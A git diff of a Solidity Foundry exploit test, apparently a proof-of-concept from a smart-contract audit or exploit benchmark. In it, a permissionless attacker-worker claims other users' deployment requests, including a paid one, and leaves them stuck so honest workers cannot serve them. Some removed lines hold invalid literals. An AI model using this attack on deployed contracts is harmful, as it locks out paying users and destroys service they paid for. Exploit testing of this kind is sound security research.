@@ -3,69 +3,69 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L00_r1 is ExhibitHarness {
-    address internal victim;
-    address internal attacker;
-    address internal legitWorker;
-    address internal feeWallet = address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578);
+    address attacker = makeAddr("attacker");
+    address legitWorker = makeAddr("legitWorker");
+    address user1 = makeAddr("user1");
+    address user2 = makeAddr("user2");
+    address paidUser = makeAddr("paidUser");
 
-    function _setupProtocol() internal {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        victim = vm.addr(0V1C);
-        attacker = vm.addr(0xEV1L);
-        legitWorker = vm.addr(0xW0RK);
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _paidRequest(bytes32 pid, string memory proposal) internal returns (bytes32 reqID) {
-        vm.prank(victim);
-        reqID = blueprint.createAgentWithToken(pid, proposal, address(0), "app.crestal.network", address(mockToken));
-    }
-
-    function _claimProbe(bytes32 pid, bytes32 reqID) internal returns (bool ok) {
-        vm.prank(legitWorker);
-        (ok,) = _probe("legitWorkerClaimsRequest", address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (pid, reqID)));
+    function _newRequest(address u) internal returns (bytes32 pid, bytes32 rid) {
+        vm.prank(u);
+        pid = blueprint.createProjectID();
+        vm.prank(u);
+        rid = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "https://server");
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-        _setupProtocol();
-
-        _victim(victim);
         _attacker(attacker);
-        _protocol(feeWallet);
+        _victim(user1);
+        _victim(user2);
+        _victim(paidUser);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        // Legitimate flow: victim pays for agent A, legit worker claims it fine.
-        bytes32 pidA = bytes32(uint256(1));
-        bytes32 reqA = _paidRequest(pidA, "proposalA");
-        bool okBefore = _claimProbe(pidA, reqA);
+        // attacker registers as a worker node (permissionless)
+        vm.prank(attacker);
+        blueprint.setWorkerPublicKey("evil-key");
+
+        // paid user creates an agent (pays 100e18)
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(paidUser, 1000e18);
+        vm.prank(paidUser);
+        mockToken.approve(address(blueprint), type(uint256).max);
+        vm.prank(paidUser);
+        blueprint.createAgentWithToken(bytes32("paidProj"), "prop", address(0), "https://s", address(mockToken));
+
+        // user1 creates a request; legit worker claims it (before attack)
+        (bytes32 pid1, bytes32 rid1) = _newRequest(user1);
+        bytes memory data1 = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, pid1, rid1
+        );
+        vm.prank(legitWorker);
+        bool okBefore = _probe("claimDeploymentRequest", address(blueprint), data1);
         assertTrue(okBefore, "probe before failed");
 
-        // Victim pays for a second agent B.
-        bytes32 pidB = bytes32(uint256(2));
-        bytes32 reqB = _paidRequest(pidB, "proposalB");
+        // user2 creates a fresh request; attacker sweeps it
+        (bytes32 pid2, bytes32 rid2) = _newRequest(user2);
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pid2, rid2); // status -> Pickup, worker = attacker
+        // attacker never submits proof
 
-        // Attacker registers as a worker and front-runs the claim of request B.
-        vm.startPrank(attacker);
-        blueprint.setWorkerPublicKey("evil-pub-key");
-        blueprint.submitDeploymentRequest(pidB, reqB);
-        vm.stopPrank();
-
-        // Request B is now permanently bound to the attacker who never submits proof.
-        (BlueprintCore.Status st, address w) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "not picked up");
-        assertEq(w, attacker, "not bound to attacker");
-
-        // Fresh legitimate claim of request B by the honest worker is now blocked.
-        bool okAfter = _claimProbe(pidB, reqB);
+        // fresh legitimate operation of the same kind now reverts
+        bytes memory data2 = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, pid2, rid2
+        );
+        vm.prank(legitWorker);
+        bool okAfter = _probe("claimDeploymentRequest", address(blueprint), data2);
         assertFalse(okAfter, "legit worker could still claim");
 
-        // Victim paid 100e18 for agent B and will never receive service.
-        assertEq(mockToken.balanceOf(victim), 800e18, "victim did not pay for unserved request");
+        // paid user's request also swept by attacker, permanently stuck
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(bytes32("paidProj"), blueprint.getLatestDeploymentRequestID(paidUser));
+        assertEq(
+            uint256(blueprint.requestDeploymentStatus(rid2).status), 2, "not Pickup"
+        );
     }
 }
-```
